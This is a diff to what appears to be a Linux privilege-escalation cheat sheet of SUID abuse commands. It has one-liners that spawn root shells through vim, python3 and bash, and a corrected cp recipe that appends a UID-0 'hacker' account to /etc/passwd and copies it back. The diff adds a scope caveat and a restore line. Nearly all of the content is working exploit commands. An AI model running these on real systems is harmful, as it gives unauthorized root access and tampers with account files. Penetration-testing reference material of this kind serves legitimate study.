@@ -81,10 +81,13 @@ vim -c ':!/bin/sh'
 # If python3 is SUID
 python3 -c 'import os; os.execl("/bin/sh", "sh", "-p")'
 
-# If cp is SUID -- overwrite /etc/passwd
+# If cp is SUID -- append a root user to a copy of /etc/passwd, then copy it back
+# (only if modifying system files is in scope; restore the backup afterwards)
 cp /etc/passwd /dev/shm/passwd.bak
-echo 'hacker:$(openssl passwd -1 password):0:0::/root:/bin/bash' >> /dev/shm/passwd_modified
+cp /etc/passwd /dev/shm/passwd_modified
+echo "hacker:$(openssl passwd -1 password):0:0::/root:/bin/bash" >> /dev/shm/passwd_modified
 cp /dev/shm/passwd_modified /etc/passwd
+# restore: cp /dev/shm/passwd.bak /etc/passwd
 
 # If bash is SUID
 bash -p
